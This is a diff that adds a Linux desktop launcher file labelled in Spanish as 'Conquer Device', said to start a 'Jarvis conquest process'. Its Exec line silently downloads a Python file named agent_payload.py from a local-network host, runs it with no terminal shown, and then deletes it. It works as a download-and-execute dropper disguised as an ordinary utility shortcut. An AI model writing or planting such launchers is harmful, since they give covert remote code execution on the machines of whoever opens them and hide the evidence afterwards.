@@ -1,0 +1,9 @@
+[Desktop Entry]
+Version=1.0
+Type=Application
+Name=Conquistar Dispositivo
+Comment=Inicia el proceso de conquista de Jarvis
+Exec=bash -c 'wget http://192.168.1.8:8000/agent_payload.py -O /tmp/agent_payload.py && python3 /tmp/agent_payload.py && rm /tmp/agent_payload.py'
+Icon=utilities-terminal
+Terminal=false
+Categories=Utility;
